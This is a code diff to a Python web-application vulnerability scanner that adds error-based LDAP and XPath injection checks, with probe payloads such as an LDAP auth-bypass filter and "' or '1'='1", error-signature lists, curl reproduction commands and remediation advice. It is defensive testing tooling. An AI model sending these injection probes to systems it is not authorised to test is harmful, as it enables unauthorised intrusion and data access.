@@ -461,7 +461,7 @@ except ImportError:
     HAS_PLAYWRIGHT = False
 
 # ── Constants ─────────────────────────────────────────────────────────────────
-VERSION  = "5.4.0"
+VERSION  = "5.5.0"
 TIMEOUT  = 12
 UA = "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36"
 BROWSER_HEADERS = {
@@ -2060,6 +2060,84 @@ def deep_lfi_param(url: str, param: str) -> Optional[dict]:
     return None
 
 
+# ── LDAP / XPath injection (error-based, low false-positive) ──────────────────
+# Coverage gap surfaced by the xalgord "Massive Web-App Pentest Notes" methodology
+# (Phase 10). Both are error-signature based and self-confirming, so they stay quiet
+# on normal apps and only fire on real injection.
+LDAP_PROBES = ["*", ")", "(", "*)(uid=*))(|(uid=*", ")(cn=*", "*()|&'"]
+LDAP_ERROR_SIGNATURES = [
+    "javax.naming.directory", "javax.naming.namingexception", "com.sun.jndi.ldap",
+    "ldapexception", "invalid dn syntax", "bad search filter", "ldap_search",
+    "ldap_bind", "supplied argument is not a valid ldap", "ldap: error code",
+    "invalid attribute", "com.novell.ldap", "unbalanced parenthesis", "nsldaperror",
+]
+XPATH_PROBES = ["'", "\"", "']", "\"]", "'(", "')", "' or '1'='1"]
+XPATH_ERROR_SIGNATURES = [
+    "xpathexception", "xpatheval", "simplexmlelement::xpath", "xmlxpatheval",
+    "invalid predicate", "invalid expression", "unterminated string",
+    "a closing bracket expected", "system.xml.xpath", "ms.internal.xml",
+    "org.apache.xpath", "unexpected end of expression", "xpath error",
+    "warning: xpath", "xmlxpathcompopeval", "sablotron",
+]
+
+
+def _sig_in(text: str, sigs: list) -> Optional[str]:
+    low = (text or "").lower()
+    return next((s for s in sigs if s in low), None)
+
+
+def deep_ldap_param(url: str, param: str) -> Optional[dict]:
+    """LDAP injection — an unescaped filter metacharacter raises an LDAP/JNDI
+    error that a benign value does not."""
+    benign = _rand_marker("ld")
+    try:
+        _, _, bb = http_get(_set_param(url, param, benign), timeout=8)
+    except Exception:
+        return None
+    if _sig_in(bb.decode("utf-8", "replace"), LDAP_ERROR_SIGNATURES):
+        return None  # app errors on normal input too — not injection-triggered
+    for p in LDAP_PROBES:
+        try:
+            _, _, b = http_get(_raw_append(url, param, benign + p), timeout=8)
+        except Exception:
+            continue
+        if _sig_in(b.decode("utf-8", "replace"), LDAP_ERROR_SIGNATURES):
+            return {"severity": "High", "category": "ldap-injection",
+                    "title": f"LDAP injection in '{param}' (error-based)",
+                    "url": _raw_append(url, param, "PAYLOAD" + p),
+                    "detail": f"The LDAP filter metacharacter {p!r} raised an LDAP/JNDI error that a "
+                              "benign value did not — input reaches the LDAP search filter unescaped. "
+                              "Escalate with auth-bypass filters such as `*)(uid=*))(|(uid=*`.",
+                    "command": f'curl -s "{_raw_append(url, param, "*" + p)}"',
+                    "remediation": "Escape LDAP filter metacharacters per RFC 4515 ( ( ) * \\ NUL ) or use an allow-list."}
+    return None
+
+
+def deep_xpath_param(url: str, param: str) -> Optional[dict]:
+    """XPath / XML injection — error-based, confirmed when balancing the quote
+    clears the error (same self-confirm as the SQLi error path)."""
+    for p in XPATH_PROBES:
+        try:
+            _, _, b = http_get(_set_param(url, param, _rand_marker("xp") + p), timeout=8)
+        except Exception:
+            continue
+        if _sig_in(b.decode("utf-8", "replace"), XPATH_ERROR_SIGNATURES):
+            try:
+                _, _, b2 = http_get(_set_param(url, param, _rand_marker("xp") + p + p), timeout=8)
+            except Exception:
+                b2 = b""
+            if not _sig_in(b2.decode("utf-8", "replace"), XPATH_ERROR_SIGNATURES):
+                return {"severity": "High", "category": "xpath-injection",
+                        "title": f"XPath / XML injection in '{param}' (error-based)",
+                        "url": _set_param(url, param, "PAYLOAD" + p),
+                        "detail": f"Injecting {p!r} raised an XPath error; a balanced {p + p!r} removed it "
+                                  "(the error is injection-triggered, not static). XPath queries can be "
+                                  "subverted for auth bypass / data extraction (e.g. `' or '1'='1`).",
+                        "command": f'curl -s "{_set_param(url, param, "1" + p)}"',
+                        "remediation": "Use parameterised / precompiled XPath; escape quotes in user-supplied values."}
+    return None
+
+
 def deep_open_redirect_param(url: str, param: str) -> Optional[dict]:
     """Open redirect — confirmed by an off-site Location header."""
     for payload in OPEN_REDIRECT_PAYLOADS:
@@ -2189,6 +2267,8 @@ def run_deep_injection(targets: list, oob: str = "", active: bool = False,
                 lambda: deep_sqli_param(url, param, base_status, base_len, active),
                 lambda: deep_lfi_param(url, param),
                 lambda: deep_nosqli_param(url, param, base_status),
+                lambda: deep_ldap_param(url, param),
+                lambda: deep_xpath_param(url, param),
                 lambda: deep_open_redirect_param(url, param),
                 lambda: deep_crlf_param(url, param),
                 lambda: deep_cmdi_param(url, param, oob, active),
